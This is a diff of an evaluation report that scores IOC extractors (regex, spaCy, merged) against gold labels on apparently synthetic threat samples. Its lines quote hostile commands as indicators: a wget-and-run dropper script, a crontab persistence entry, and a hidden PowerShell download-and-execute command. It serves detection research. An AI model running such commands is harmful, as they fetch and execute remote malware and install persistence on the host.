@@ -50,11 +50,11 @@
 ### spaCy
 - **missed** (5): file: kettle.arm7; file: kettle.mips; file: kettle.x86; command: echo "*/5 * * * * /var/tmp/.kettled" | crontab -; file: .kettle.pid
 - **extra** (0): none
-- **context_wrong** (2): domain: google.com (gold benign, got malicious); file_path: /dev/shm/.kettle_lock (gold malicious, got unclear)
+- **context_wrong** (2): command: cd /tmp; wget http://45.142.122.88/kettle.sh; chmod +x kettle.sh; sh kettle.sh (gold malicious, got unclear); file_path: /dev/shm/.kettle_lock (gold malicious, got unclear)
 ### merged
 - **missed** (5): file: kettle.arm7; file: kettle.mips; file: kettle.x86; command: echo "*/5 * * * * /var/tmp/.kettled" | crontab -; file: .kettle.pid
 - **extra** (0): none
-- **context_wrong** (2): domain: google.com (gold benign, got malicious); file_path: /dev/shm/.kettle_lock (gold malicious, got unclear)
+- **context_wrong** (2): command: cd /tmp; wget http://45.142.122.88/kettle.sh; chmod +x kettle.sh; sh kettle.sh (gold malicious, got unclear); file_path: /dev/shm/.kettle_lock (gold malicious, got unclear)
 
 ## ransomware_note_encryption_log
 ### regex
@@ -92,11 +92,11 @@
 ### spaCy
 - **missed** (2): file_path: C:\Program Files (x86)\Microsoft\EdgeUpdate\MicrosoftEdgeUpdate.exe; file: MicrosoftEdgeUpdate.exe
 - **extra** (1): file_path: C:\Program
-- **context_wrong** (4): file_path: C:\ProgramData\MsEdgeSync\sync.dat (gold malicious, got unclear); domain: edge-sync-update.com (gold malicious, got unclear); hash: 3b5f1c8e9a2d7f4b6c0e1a9d8b7c6f5e (gold malicious, got unclear); hash: 9a8b7c6d5e4f3a2b1c0d9e8f7a6b5c4d3e2f1a0b (gold malicious, got unclear)
+- **context_wrong** (3): file_path: C:\ProgramData\MsEdgeSync\sync.dat (gold malicious, got unclear); hash: 3b5f1c8e9a2d7f4b6c0e1a9d8b7c6f5e (gold malicious, got unclear); hash: 9a8b7c6d5e4f3a2b1c0d9e8f7a6b5c4d3e2f1a0b (gold malicious, got unclear)
 ### merged
 - **missed** (1): file_path: C:\Program Files (x86)\Microsoft\EdgeUpdate\MicrosoftEdgeUpdate.exe
 - **extra** (1): file_path: C:\Program
-- **context_wrong** (4): file_path: C:\ProgramData\MsEdgeSync\sync.dat (gold malicious, got unclear); domain: edge-sync-update.com (gold malicious, got unclear); hash: 3b5f1c8e9a2d7f4b6c0e1a9d8b7c6f5e (gold malicious, got unclear); hash: 9a8b7c6d5e4f3a2b1c0d9e8f7a6b5c4d3e2f1a0b (gold malicious, got unclear)
+- **context_wrong** (3): file_path: C:\ProgramData\MsEdgeSync\sync.dat (gold malicious, got unclear); hash: 3b5f1c8e9a2d7f4b6c0e1a9d8b7c6f5e (gold malicious, got unclear); hash: 9a8b7c6d5e4f3a2b1c0d9e8f7a6b5c4d3e2f1a0b (gold malicious, got unclear)
 
 ## ti_blog_loader_campaign
 ### regex
@@ -106,9 +106,9 @@
 ### spaCy
 - **missed** (2): file: Invoice_Nov.iso; mutex: Remcos_Mutex_Inj_qp77
 - **extra** (0): none
-- **context_wrong** (6): file: Invoice_Nov.lnk (gold malicious, got unclear); command: powershell.exe -w hidden -ep bypass -c "iwr https://cdn-assets-sync.top/q/pine.ps1 | iex" (gold malicious, got unclear); url: https://cdn-assets-sync.top/q/pine.ps1 (gold malicious, got unclear); domain: www.google.com (gold benign, got malicious); domain: login.microsoftonline.com (gold benign, got malicious); hash: 6f1e3c0a9b27d48e5a1f0c39e2d7b6a48c1f05e9d3a7b2c6e8f4a1d0c9b3e7f2 (gold malicious, got unclear)
+- **context_wrong** (4): file: Invoice_Nov.lnk (gold malicious, got unclear); command: powershell.exe -w hidden -ep bypass -c "iwr https://cdn-assets-sync.top/q/pine.ps1 | iex" (gold malicious, got unclear); url: https://cdn-assets-sync.top/q/pine.ps1 (gold malicious, got unclear); hash: 6f1e3c0a9b27d48e5a1f0c39e2d7b6a48c1f05e9d3a7b2c6e8f4a1d0c9b3e7f2 (gold malicious, got unclear)
 ### merged
 - **missed** (2): file: Invoice_Nov.iso; mutex: Remcos_Mutex_Inj_qp77
 - **extra** (0): none
-- **context_wrong** (6): file: Invoice_Nov.lnk (gold malicious, got unclear); command: powershell.exe -w hidden -ep bypass -c "iwr https://cdn-assets-sync.top/q/pine.ps1 | iex" (gold malicious, got unclear); url: https://cdn-assets-sync.top/q/pine.ps1 (gold malicious, got unclear); domain: www.google.com (gold benign, got malicious); domain: login.microsoftonline.com (gold benign, got malicious); hash: 6f1e3c0a9b27d48e5a1f0c39e2d7b6a48c1f05e9d3a7b2c6e8f4a1d0c9b3e7f2 (gold malicious, got unclear)
+- **context_wrong** (4): file: Invoice_Nov.lnk (gold malicious, got unclear); command: powershell.exe -w hidden -ep bypass -c "iwr https://cdn-assets-sync.top/q/pine.ps1 | iex" (gold malicious, got unclear); url: https://cdn-assets-sync.top/q/pine.ps1 (gold malicious, got unclear); hash: 6f1e3c0a9b27d48e5a1f0c39e2d7b6a48c1f05e9d3a7b2c6e8f4a1d0c9b3e7f2 (gold malicious, got unclear)
 
